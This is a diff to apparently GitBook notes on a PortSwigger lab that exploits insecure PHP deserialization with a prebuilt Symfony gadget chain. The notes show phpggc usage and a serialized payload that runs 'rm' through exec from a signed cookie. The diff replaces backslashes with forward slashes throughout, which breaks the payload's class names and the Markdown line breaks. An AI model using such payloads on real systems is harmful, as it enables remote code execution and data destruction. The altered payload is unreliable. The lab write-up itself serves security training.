@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   PHP Deserialization with a Prebuilt Gadget Chain notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: box-open
@@ -27,11 +27,11 @@ layout:
 
 {% embed URL="https://portswigger.net/web-security/deserialization/exploiting/lab-deserialization-exploiting-php-deserialization-with-a-pre-built-gadget-chain" %}
 
-This lab uses a session mechanism based on PHP serialization using a signed **cookie**. \
-The application is based on a current PHP **framework**, without access to the source code. \
+This lab uses a session mechanism based on PHP serialization using a signed **cookie**. /
+The application is based on a current PHP **framework**, without access to the source code. /
 Despite this, unsecured deserialization can be exploited via pre-existing **gadget chains**.
 
-Objective:\
+Objective:/
 delete the `/home/carlos/morale.txt` file.
 
 Identifier provided:
@@ -97,7 +97,7 @@ List of gadgets available with `phpggc`:
 ./phpggc -l
 ```
 
-Symfony 4 allows the use of channels **RCE**. \
+Symfony 4 allows the use of channels **RCE**. /
 The selected chain:
 
 ```
@@ -118,7 +118,7 @@ Serialized PHP object generated:
 
 {% code overflow="wrap" %}
 ```json
-O:47:"Symfony\Component\Cache\Adapter\TagAwareAdapter":2:{s:57:"Symfony\Component\Cache\Adapter\TagAwareAdapterdeferred";a:1:{i:0;O:33:"Symfony\Component\Cache\CacheItem":2:{s:11:"*poolHash";i:1;s:12:"*innerItem";s:26:"rm /home/carlos/morale.txt";}}s:53:"Symfony\Component\Cache\Adapter\TagAwareAdapterpool";O:44:"Symfony\Component\Cache\Adapter\ProxyAdapter":2:{s:54:"Symfony\Component\Cache\Adapter\ProxyAdapterpoolHash";i:1;s:58:"Symfony\Component\Cache\Adapter\ProxyAdaptersetInnerItem";s:4:"exec";}}
+O:47:"Symfony/Component/Cache/Adapter/TagAwareAdapter":2:{s:57:"Symfony/Component/Cache/Adapter/TagAwareAdapterdeferred";a:1:{i:0;O:33:"Symfony/Component/Cache/CacheItem":2:{s:11:"*poolHash";i:1;s:12:"*innerItem";s:26:"rm /home/carlos/morale.txt";}}s:53:"Symfony/Component/Cache/Adapter/TagAwareAdapterpool";O:44:"Symfony/Component/Cache/Adapter/ProxyAdapter":2:{s:54:"Symfony/Component/Cache/Adapter/ProxyAdapterpoolHash";i:1;s:58:"Symfony/Component/Cache/Adapter/ProxyAdaptersetInnerItem";s:4:"exec";}}
 ```
 {% endcode %}
 
@@ -174,6 +174,6 @@ After URL encoding, the cookie is injected into the HTTP request.
 
 **Result**
 
-The signed cookie is accepted by the application\
-The  gadget chain  Symfony is executed\
+The signed cookie is accepted by the application/
+The  gadget chain  Symfony is executed/
 The `/home/carlos/morale.txt` file is deleted
